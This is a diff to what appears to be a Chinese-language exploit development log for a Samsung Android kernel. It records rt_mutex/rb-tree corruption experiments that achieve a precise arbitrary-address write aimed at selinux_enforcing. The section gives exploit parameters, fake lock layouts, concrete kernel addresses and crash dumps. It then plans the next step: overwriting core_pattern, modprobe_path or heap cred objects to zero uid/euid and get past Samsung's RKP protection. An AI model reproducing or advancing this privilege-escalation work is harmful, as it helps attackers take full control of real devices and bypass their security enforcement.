@@ -2983,3 +2983,49 @@ MCAST(264B)          **buf+0xb8 确实落在 node+0x38**（o78: [5] 通过、loc
   right = 0（child=0 ⇒ 写 *(parent+8)=0）
 ⇒ 无论设备擦 tree_entry 还是 pi_tree，都是同一次干净写；期望 getenforce=Permissive
 ```
+
+## A214–A216 ★★★★ 写原语完全成立：精确写到 selinux_enforcing（被 RKP 只读拦截）
+
+### A214 `G12_PI_DUP=1` —— 同时写 tree_entry 与 pi_tree 两套槽
+```
+buf+0x80/0x88/0x90 = pc/right/left      (waiter+0x00/0x08/0x10)
+buf+0x98/0xa0/0xa8 = pc/right/left      (waiter+0x18/0x20/0x28，pi_tree)
+```
+实测 KP1611：**链走到 [9] 的 wake**（`lr=try_to_wake_up+0x4c`，`x0=0x00000001000007c8`
+= task+0x8c8 而 task=0x100000000 是坏值）⇒ 说明 [5][6][7](erase)[8] 全部通过。
+
+### A215 `G12_LM_SELF=1` + `G12_FLOCK_SB=0x3c60` —— 假锁放进 MCAST 缓冲内，跳过 wake
+```
+lk = buf = base+0x3c60 ; wait_lock@lk+0, waiters.rb_root@lk+0x10, leftmost@lk+0x18, owner@lk+0x20
+buf+0x10 = 0（rb_root）、buf+0x18 = &waiter(=base+0x3ce0)、buf+0x20 = 0（owner）
+⇒ [9] 里 prerequeue_top_waiter == rt_mutex_top_waiter(lock) ⇒ **不调用 wake_up_process**
+```
+实测 KP1612（未清零 owner）：`lr=+0x330`（erase 已执行）→ 在 `+0x35c ldr w11,[owner,#64]`
+崩溃，owner 是垃圾 ⇒ 证明 [9] 读的就是 lk+0x20。
+
+### A216 ★★★★ 清零后：**精确写目标命中，但目标页是只读**
+```
+G12_FLOCK_SB=0x3c60 G12_PI_DUP=1 G12_LM_SELF=1
+G12_R1_PC=0xffffff800a4e51f8（parent = selinux_enforcing−8） G12_R1_RIGHT=0
+
+KP1613:
+ Unable to handle kernel **write to read-only memory at virtual address ffffff800a4e5200**
+ pc : rb_erase_cached+0x180/0x3f8     lr : rt_mutex_adjust_prio_chain+0x330
+ x0 : ffffff801f4b3ce0 (node = buf+0x80 ✓)   x1 : ffffff801f4b3c70 (&lock->waiters ✓)
+⇒ ① 判据 A 从"能擦除"升级为"**地址与值都由我们指定**"：写 = *(parent+8) = right
+   ② 该地址正是 selinux_enforcing(0xffffff800a4e5200)，**写入被 RKP 的只读映射拦住**
+   ③ 同一页还有 rkp_init_data / rkp_started / rkp_s_bitmap_ro ⇒ 这是 RKP 自己保护的页
+```
+
+### 结论与下一步（写原语的形状约束 + 换目标）
+```
+形状（a）: *(parent+8 或 +16) = child(=right)      parent = pc & ~3        —— 任意地址 ← 任意值（值受限）
+形状（b）: *(child) = pc                          仅当 child != 0        —— 若 child 指向只读页 ⇒ 崩溃
+⇒ 想写「非零且位于只读页」的值（如 init_cred）会先被 (b) 打到只读页 ⇒ 必须挑可写目标
+
+下一轮候选（每次一跑，看是否出现 "write to read-only memory"）：
+ 1) core_pattern  0xffffff800ac70238     写 0 测可写性
+ 2) init_cred / modprobe_path / init_user_ns 同法测页属性
+ 3) 若 .data 普遍只读 ⇒ 改打**可写内存**：cred 对象(heap, +4/+20 写 0 ⇒ uid/euid=0) 或 task->addr_limit
+    （注意 A163：Samsung RKP 会报 "RKP CRED PROTECTION VIOLATION" —— 需要用本轮这个**精确**写复测）
+```
